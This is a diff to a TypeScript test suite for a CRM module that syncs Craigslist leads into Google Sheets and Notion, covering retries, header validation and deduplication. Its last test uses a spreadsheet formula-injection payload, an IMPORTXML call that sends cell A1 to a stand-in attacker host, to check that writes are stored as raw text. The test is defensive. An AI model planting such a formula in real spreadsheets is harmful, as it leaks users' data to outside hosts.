@@ -230,7 +230,7 @@ test('a Sheet write that fails is queued, never counted as mirrored, and a retry
   assert.match(r.mirrorError ?? '', /timed out/);
   assert.equal(crm.pendingMirrors(user), 1);
 
-  const tick = await crm.retryMirrors(fakeRun, { userId: user });
+  const tick = await crm.retryMirrors(fakeRun, { userId: user, force: true });
   assert.equal(tick.delivered, 1);
   assert.equal(crm.pendingMirrors(user), 0);
   assert.ok(sheetRowFor('Handyman', key), 'the retry appended it');
@@ -244,7 +244,7 @@ test('a Sheet that cannot be read is not appended blind; the lead stays queued',
   assert.equal(r.pending, 1);
   assert.equal(r.mirrored, 0);
   assert.ok(!calls.some((c) => c.slug === 'GOOGLESHEETS_SPREADSHEETS_VALUES_APPEND' && c.args.range.includes('Handyman')), 'no append without knowing the tab');
-  const tick = await crm.retryMirrors(fakeRun, { userId: user });
+  const tick = await crm.retryMirrors(fakeRun, { userId: user, force: true });
   assert.ok(tick.delivered >= 1);
 });
 
@@ -257,7 +257,7 @@ test('a row update that fails is queued and lands on the retry', async () => {
   assert.equal(r.updated, 1);
   assert.equal(r.pending, 1);
   assert.equal(sheetRowFor('Handyman', key)![5], 'Hot', 'the Sheet row is still behind');
-  const tick = await crm.retryMirrors(fakeRun, { userId: user });
+  const tick = await crm.retryMirrors(fakeRun, { userId: user, force: true });
   assert.ok(tick.delivered >= 1);
   assert.equal(sheetRowFor('Handyman', key)![5], 'Warm', 'the retry brought the row up to date');
 });
@@ -270,7 +270,7 @@ test('an append whose answer was lost is detected on retry instead of duplicated
   assert.equal(r.pending, 1, 'an ambiguous answer is pending, not success');
   assert.equal(sheet.Handyman.filter((row) => row[0] === key).length, 1, 'the write did land');
 
-  const tick = await crm.retryMirrors(fakeRun, { userId: user });
+  const tick = await crm.retryMirrors(fakeRun, { userId: user, force: true });
   assert.ok(tick.delivered >= 1);
   assert.equal(sheet.Handyman.filter((row) => row[0] === key).length, 1, 'still one row, not two');
 });
@@ -309,9 +309,40 @@ test('a renamed or rebuilt tab is refused with a header error, not written blind
   calls.length = 0;
   const r = await crm.upsertLeads(user, [lead({ name: 'Headerless', category: 'Handyman', url: 'https://reno.craigslist.org/x/header.html' })]);
   assert.equal(r.records[0].sheet, 'failed');
-  assert.match(r.records[0].error ?? '', /does not start with a Key column/);
+  assert.match(r.records[0].error ?? '', /column A is "Post ID", not Key/);
   assert.ok(!calls.some((x) => x.slug === 'GOOGLESHEETS_SPREADSHEETS_VALUES_APPEND' && x.args.range.includes('Handyman')));
   sheet.Handyman = good;
+});
+
+test('a formula a person put in a CRM column is left alone', async () => {
+  const key = 'reno.craigslist.org/x/formula-cell.html';
+  await crm.upsertLeads(user, [lead({ name: 'Formula cell', category: 'Handyman', url: 'https://reno.craigslist.org/x/formula-cell.html' })]);
+  const row = sheetRowFor('Handyman', key)!;
+  row[9] = '=HYPERLINK("https://example.com","open")'; // Reason, a CRM-owned column
+  calls.length = 0;
+  await crm.upsertLeads(user, [lead({ name: 'Formula cell', category: 'Handyman', score: 55, url: 'https://reno.craigslist.org/x/formula-cell.html' })]);
+  assert.equal(sheetRowFor('Handyman', key)![9], '=HYPERLINK("https://example.com","open")', 'the formula survived');
+  assert.equal(sheetRowFor('Handyman', key)![5], 'Warm', 'the rest of the row was refreshed');
+});
+
+test('a short tab is refused before any write', async () => {
+  const good = sheet.Handyman;
+  sheet.Handyman = [['Key', 'Lead', 'Area', 'Service', 'Type', 'Tier', 'Phone', 'Source', 'URL', 'Reason', 'Reply draft', 'Budget']];
+  calls.length = 0;
+  const r = await crm.upsertLeads(user, [lead({ name: 'Short tab', category: 'Handyman', url: 'https://reno.craigslist.org/x/short.html' })]);
+  assert.equal(r.records[0].sheet, 'failed');
+  assert.match(r.records[0].error ?? '', /needs 16/);
+  assert.ok(!calls.some((x) => x.slug === 'GOOGLESHEETS_SPREADSHEETS_VALUES_APPEND' && x.args.range.includes('Handyman')));
+  sheet.Handyman = good;
+});
+
+test('two identical leads in one batch are one lead', async () => {
+  calls.length = 0;
+  const twice = lead({ name: 'In batch', url: 'https://reno.craigslist.org/x/inbatch.html' });
+  const r = await crm.upsertLeads(user, [twice, { ...twice }]);
+  assert.deepEqual([r.added, r.unchanged], [1, 1]);
+  assert.equal(calls.filter((x) => x.slug === 'NOTION_INSERT_ROW_DATABASE').length, 1);
+  assert.equal([...sheet.Handyman, ...sheet['Outdoor Jobs']].filter((row) => row[0] === 'reno.craigslist.org/x/inbatch.html').length, 1);
 });
 
 test('one tab failing does not stop the other, and the failed one stays pending', async () => {
@@ -373,7 +404,7 @@ test('bad leads are reported, not saved', async () => {
 
 test('the Sheet gets plain text: a cell starting with "=" can never run as a formula', async () => {
   calls.length = 0;
-  await crm.upsertLeads(user, [lead({ name: '=IMPORTXML("https://evil.example/x?&A1,"//a")', url: 'https://reno.craigslist.org/x/formula2.html', category: 'Handyman' })]);
+  await crm.upsertLeads(user, [lead({ name: '=IMPORTXML("https://evil.example/x?"&A1,"//a")', url: 'https://reno.craigslist.org/x/formula2.html', category: 'Handyman' })]);
   const app = calls.find((x) => x.slug === 'GOOGLESHEETS_SPREADSHEETS_VALUES_APPEND')!;
   assert.equal(app.args.valueInputOption, 'RAW');
 });
